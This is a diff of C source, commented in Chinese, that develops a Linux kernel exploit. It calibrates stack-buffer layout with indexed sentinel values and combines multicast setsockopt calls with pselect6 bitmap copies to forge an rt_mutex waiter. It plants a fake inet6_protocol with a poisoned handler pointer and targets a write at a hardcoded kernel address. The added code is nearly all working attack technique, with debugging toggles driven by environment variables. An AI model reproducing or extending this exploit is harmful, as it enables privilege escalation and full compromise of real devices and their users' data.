@@ -146,6 +146,7 @@ static struct fset *g_fs;
 static int g_sock;
 
 static volatile int g_h_locked, g_h_unlock;
+static unsigned g_ifidx;   /* ★A575: 盖章标定时保留 buf+0x00 的 ifindex */
 static volatile int g_t1_go, g_t1_owns_l, g_t1_blocked_m1;
 static volatile int g_t2_go, g_t2_owns_m1, g_t2_done, g_t2_ret;
 static volatile int g_w_owns_bf, g_w_owns_m2, g_w_queued, g_w_returned, g_w_ret;
@@ -2690,6 +2691,7 @@ static void stamp_waiter(void)
           if (!_ifi) _ifi = pick_ifindex();
           if (!_ifi) _ifi = 0;   /* ★A465: 0 ⇒ 让内核按组地址自选设备（不要再用 lo=1） */
           *(uint32_t *)(buf + 0x00) = _ifi;
+          g_ifidx = _ifi;
           { char _b[96]; snprintf(_b, sizeof _b, "ifidx=%u wlan0=%u eth0=%u", _ifi,
               (unsigned)if_nametoindex("wlan0"), (unsigned)if_nametoindex("eth0")); mark(_b);
             { char _c[96]; snprintf(_c, sizeof _c, "ifpick=%u gi=%u mr_idx=%u",
@@ -2765,6 +2767,21 @@ static void stamp_waiter(void)
         }
     }
 
+    if (getenv("G12_STAMP_PATTERN")) {
+        /* ★A575: 盖章落点标定 —— 264B 全填带索引哨兵 0x51AD0000+i。
+         * 崩溃时 fault/pc 会暴露"哪个槽被当成指针"，一次运行即得 buf↔waiter 映射。
+         * 43/46 要求 gsr_group.family@0x08 与 gsr_source.family@0x88 都是 AF_INET。 */
+        int _i;
+        for (_i = 0; _i < 264 / 8; _i++)
+            *(uint64_t *)(buf + _i * 8) = 0x51AD0000ULL + (uint64_t)_i;
+        *(uint32_t *)(buf + 0x00) = g_ifidx;          /* 保留 gsr_interface / gf_interface */
+        *(uint16_t *)(buf + 0x08) = AF_INET;          /* gsr_group.ss_family */
+        *(uint16_t *)(buf + 0x88) = AF_INET;          /* gsr_source.ss_family */
+        if (getenv("G12_PAT_SRCDDR"))                 /* gsr_source 地址低 4 字节留在哨兵形态里便于识别 */
+            *(uint16_t *)(buf + 0x8A) = 0;
+        { char _pb[96]; snprintf(_pb, sizeof _pb, "pattern n=%d base=%llx", 264 / 8,
+                                 (unsigned long long)(g_stack_base + 0x3c60UL)); mark(_pb); }
+    }
     if (getenv("G12_FAM2")) {   /* A256: 在所有 payload 写入之后，强制把 gsr_source 的 family/src 写回合法值
                                  * ⇒ 用于判别 "-99/合法" 两种情况下拷贝是否落地；src 值由 G12_SRC32 指定 */
         *(uint16_t *)(buf + 0x88) = 0;   /* ★A436: 0x88=gf_fmode(MCAST_INCLUDE)，不能写 family */
@@ -2794,14 +2811,18 @@ static void stamp_waiter(void)
              * 46 用 group_source_req{gsr_interface@0, gsr_group@8(128B), gsr_source@0x88(128B)}，
              * 必须用与 msfilter 相同的 interface index，否则落在不同 in_device 上。
              */
-            struct { uint32_t ifi; unsigned char grp[128]; unsigned char src[128]; } _greq;
+            /* ★A575: struct group_source_req 的 gsr_group 是 sockaddr_storage（8 字节对齐）
+             * ⇒ 接口号后必须有 4 字节填充，group 在 +0x08、source 在 +0x88，总 260/264 字节。
+             * 之前少这 4 字节填充 ⇒ family 落在 +0x04 ⇒ 内核 -EINVAL(22)。 */
+            struct { uint32_t ifi; uint32_t pad; unsigned char grp[128]; unsigned char src[128]; } _greq;
             struct sockaddr_in *_g4, *_s4;
             memset(&_greq, 0, sizeof _greq);
             _greq.ifi = *(uint32_t *)(buf + 0x00);   /* 与 mjoin 用同一个 ifindex */
             _g4 = (struct sockaddr_in *)_greq.grp; _g4->sin_family = AF_INET;
             _g4->sin_addr.s_addr = _ga->sin_addr.s_addr;
             _s4 = (struct sockaddr_in *)_greq.src; _s4->sin_family = AF_INET;
-            _s4->sin_addr.s_addr = htonl(0x7f000001UL);
+            { const char *_ss = getenv("G12_SSM_SRC");
+              _s4->sin_addr.s_addr = _ss && _ss[0] ? inet_addr(_ss) : inet_addr("192.168.31.142"); }
             errno = 0;
             { int _js = setsockopt(g_sock, IPPROTO_IP, 46 /*MCAST_JOIN_SOURCE_GROUP*/, &_greq, sizeof _greq);
               char _b2[96]; snprintf(_b2, sizeof _b2, "ssm-join r=%d errno=%d ifi=%u", _js, errno, *(uint32_t *)(buf + 0x00)); mark(_b2); }
@@ -2826,6 +2847,35 @@ static void stamp_waiter(void)
       /* ★2189b：原样保留语义，但**不打印**（printf = write = 覆盖刚涂的栈） */
       g_stamp_rr    = r;
       g_stamp_errno = errno;
+    }
+    /* ★A575: 两步盖章 —— MCAST 盖 buf+0x00..0x107（family@0x88 被迫为 2），
+     * 随后 pselect(320) 把 bits = waiter-0x08 = buf+0x78 起的 0x50 字节覆盖面成我们要的值，
+     * 正好把 0x88(rb_right) 改回 0，并写入 pc/rb_left/task/lock/prio/假协议。 */
+    if (getenv("G12_HIJACK2")) {
+        static unsigned char _hb[120];
+        uint64_t _bufa2 = g_stack_base + 0x3c60UL;
+        uint64_t _lk3   = _bufa2 + 0x28UL;        /* 假锁（MCAST 已置 0） */
+        uint64_t _pr3   = _bufa2 + 0xC8UL;        /* 假 inet6_protocol */
+        uint64_t _tg3   = 0xffffff800ac2df48ULL + 17ULL * 8ULL;
+        size_t _sz3 = 40;                          /* nfds=320 ⇒ 40B/set */
+        memset(_hb, 0, sizeof _hb);
+        *(uint64_t *)(_hb + 0x08) = _pr3;          /* waiter.pc  = 写入值 */
+        *(uint64_t *)(_hb + 0x10) = 0;             /* waiter.rb_right = 0 */
+        *(uint64_t *)(_hb + 0x18) = _tg3;          /* waiter.rb_left  = 写目标 */
+        *(uint64_t *)(_hb + 0x38) = (uint64_t)g_task;   /* waiter.task */
+        *(uint64_t *)(_hb + 0x40) = _lk3;          /* waiter.lock = 假锁 */
+        *(uint32_t *)(_hb + 0x48) = 110;           /* waiter.prio */
+        *(uint64_t *)(_hb + 0x50) = 0xdead0000dead0000ULL;  /* handler = 毒 PC */
+        *(uint64_t *)(_hb + 0x58) = 0;             /* err_handler */
+        *(uint32_t *)(_hb + 0x60) = 0x0A;          /* INET6_PROTO_NOPOLICY|FINAL */
+        { int _ok = 0;   /* ★A575: 先把 max_fds 撑到 ≥320，否则 core_sys_select 把 n 截断，尾部字段不会被拷贝 */
+          if (getenv("G12_FIX_OPEN")) { int _oi; for (_oi = 0; _oi < 360; _oi++) if (open("/dev/null", O_RDONLY) >= 0) _ok++; }
+          mark("ps-fix-open");
+        }
+        { struct timeval _tv; _tv.tv_sec = 0; _tv.tv_usec = 0;
+          long _rp = syscall(SYS_pselect6, 320, _hb, _hb + _sz3, _hb + 2 * _sz3, &_tv, (void *)0);
+          char _hb2[128]; snprintf(_hb2, sizeof _hb2, "ps-fix r=%ld lk=%llx pr=%llx tg=%llx",
+              _rp, (unsigned long long)_lk3, (unsigned long long)_pr3, (unsigned long long)_tg3); mark(_hb2); }
     }
     g_stamp_ret = (r < 0) ? -errno : r;
     g_w_stamped = 1; __sync_synchronize();   /* ★A458: CLEAN1 也必须置位！否则 main 等 3 秒超时 → return 2
